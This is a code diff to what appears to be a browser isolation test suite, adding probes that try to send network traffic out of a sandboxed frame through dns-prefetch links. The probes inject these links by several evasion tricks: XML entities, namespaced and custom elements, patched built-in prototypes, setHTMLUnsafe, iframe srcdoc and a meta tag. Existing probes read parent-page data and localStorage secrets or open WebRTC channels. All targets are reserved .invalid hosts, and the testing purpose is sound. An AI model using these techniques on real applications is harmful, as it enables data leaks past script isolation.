@@ -16,6 +16,13 @@ const RTC = `(async()=>{const p=new RTCPeerConnection({iceServers:[{urls:'stun:'
 /** 小框裡沒有 out()，直接回報給最上層 */
 const nestedRtc = 'const RTC=' + JSON.stringify(RTC).replace(/</g, '\\u003c') + ".replace('STUN',JSON.stringify(STUN)).replace('HITTOP()','top.postMessage('+JSON.stringify({t:'iso-hit',id:ID}).replace(/\"/g,\"'\")+',\"*\")');const S='<scr'+'ipt>'+RTC+'</scr'+'ipt>';const i=document.createElement('iframe');"
 
+/**
+ * 預先連線：頁面自己看不到有沒有連出去，所以看 link 有沒有真的進到頁面。
+ * 有沒有查網域由 scripts/isolation-check.cjs 看瀏覽器的連線紀錄；.invalid 是保留的假網域，查不到東西。
+ */
+const pre = (id: string, make: string) => ({ id: `pre-${id}`, group: 'send' as const, js: `const REL='dns-pre'+'fetch',URL_='http://iso-pre-${id}.invalid',TAG='<li'+'nk rel="'+REL+'" href="'+URL_+'">',X='http://www.w3.org/1999/xhtml',box=document.body.appendChild(document.createElement('div'));${make};
+setTimeout(()=>{const l=box.querySelector('*|link');l instanceof HTMLLinkElement?out():no('沒有 link')},300)` })
+
 export const PROBES: Probe[] = [
     { id: 'parent', group: 'read', name: '讀 App 的畫面', js: `if(parent.document.title||top.document.title)out()` },
     { id: 'local', group: 'read', name: '讀 App 存的設定', js: `if(localStorage.getItem('iso-secret')===SECRET)out()` },
@@ -49,7 +56,17 @@ export const PROBES: Probe[] = [
     { id: 'rtc-js', group: 'send', name: '小框裡的視訊連線 3', js: `${nestedRtc}i.src='javascript:'+encodeURIComponent(RTC);document.body.append(i)` },
     { id: 'rtc-blob', group: 'send', name: '小框裡的視訊連線 4', js: `${nestedRtc}i.src=URL.createObjectURL(new Blob([S],{type:'text/html'}));document.body.append(i)` },
     { id: 'rtc-self', group: 'send', name: '換掉自己再視訊連線', js: `${nestedRtc}location.href=URL.createObjectURL(new Blob([S],{type:'text/html'}))` },
-    { id: 'rtc-write', group: 'send', name: '重寫自己再視訊連線', js: `${nestedRtc}document.open();document.write(S);document.close()` }
+    { id: 'rtc-write', group: 'send', name: '重寫自己再視訊連線', js: `${nestedRtc}document.open();document.write(S);document.close()` },
+    { name: '預先連線 1', ...pre('make', `const l=document.createElement('link');l.rel=REL;l.href=URL_;box.append(l)`) },
+    { name: '預先連線 2', ...pre('html', `box.innerHTML=TAG`) },
+    { name: '預先連線 3', ...pre('ns', `const l=document.createElementNS(X,'h:link');l.setAttribute('rel',REL);l.setAttribute('href',URL_);box.append(l)`) },
+    { name: '預先連線 4', ...pre('xml', `const d=new DOMParser().parseFromString('<!DOCTYPE a [<!ENTITY e "&#60;h:li'+'nk xmlns:h=\\''+X+'\\' rel=\\''+REL+'\\' href=\\''+URL_+'\\'/>">]><a>&e;</a>','text/xml');box.append(document.importNode(d.documentElement,true))`) },
+    { name: '預先連線 5', ...pre('extend', `class L extends HTMLLinkElement{};customElements.define('x-l'+Math.random().toString(36).slice(2),L,{extends:'link'});const l=new L();l.rel=REL;l.href=URL_;box.append(l)`) },
+    { name: '預先連線 6', ...pre('patched', `RegExp.prototype.exec=()=>null;String.prototype.replace=function(){return String(this)};Function.prototype.call=function(){};box.insertAdjacentHTML('beforeend',TAG)`) },
+    { name: '預先連線 7', ...pre('xmldoc', `const e=new Document().createElementNS(X,'div');e.innerHTML='<h:li'+'nk xmlns:h="'+X+'" rel="'+REL+'" href="'+URL_+'"/>';box.append(e)`) },
+    { name: '預先連線 8', ...pre('unsafe', `box.setHTMLUnsafe?box.setHTMLUnsafe(TAG):box.append(document.createRange().createContextualFragment(TAG))`) },
+    { name: '小框裡的預先連線', id: 'pre-frame', group: 'send', js: `const i=document.createElement('iframe');i.srcdoc='<li'+'nk rel="dns-pre'+'fetch" href="http://iso-pre-frame.invalid">';document.body.append(i);i instanceof HTMLIFrameElement?setTimeout(out,300):no('沒有小框')` },
+    { name: '改現有的 meta', id: 'pre-meta', group: 'send', js: `const m=document.querySelector('meta')||document.createElement('meta');m.httpEquiv='x-dns-pre'+'fetch-control';m.content='on';document.head.append(m);const a=document.createElement('a');a.href='http://iso-pre-meta.invalid';a.textContent='x';document.body.append(a);m instanceof HTMLMetaElement?setTimeout(out,300):no('沒有 meta')` }
 ]
 
 /** 包成一段可以執行的程式 */
